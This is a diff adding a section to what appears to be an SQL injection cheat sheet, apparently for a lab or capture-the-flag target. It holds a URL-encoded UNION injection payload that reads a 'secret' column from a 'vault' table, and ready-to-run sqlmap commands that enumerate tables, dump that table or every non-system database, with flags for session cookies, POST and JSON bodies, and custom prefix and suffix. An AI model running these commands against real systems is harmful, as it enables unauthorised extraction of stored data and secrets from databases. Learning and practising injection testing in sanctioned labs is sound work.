@@ -135,6 +135,17 @@ role-only pages (approvals, admin).
 `/photo/0%20UNION%20SELECT%201%2Citem%2C3%2Csecret%20FROM%20vault--`
 (`curl --path-as-is` if `..`/odd characters get normalized).
 
+## With sqlmap (standard tool)
+`--technique=U` = UNION only. It counts the columns and finds the visible one by itself.
+```bash
+sqlmap -u "$T/photo/1*" --technique=U --batch --tables                 # path input: * marks it
+sqlmap -u "$T/photo/1*" --technique=U --batch -T vault --dump
+sqlmap -u "$T/search?q=a" -p q --technique=U --batch --dump-all --exclude-sysdbs   # every table
+```
+- Logged in: `--cookie "session=<cookie>"`. POST form: `--data "q=a"`. JSON: `--data '{"q":"a*"}'`.
+- Already know N? `--union-cols=4`. sqlmap misses the LIKE context? `--prefix "zzz'" --suffix "-- -"`.
+- More (forms, JSON, headers, `-r` request file): [tools/sqlmap.md](../tools/sqlmap.md).
+
 ## Script
 Finds N, the visible column and runs your query (or lists tables):
 ```bash
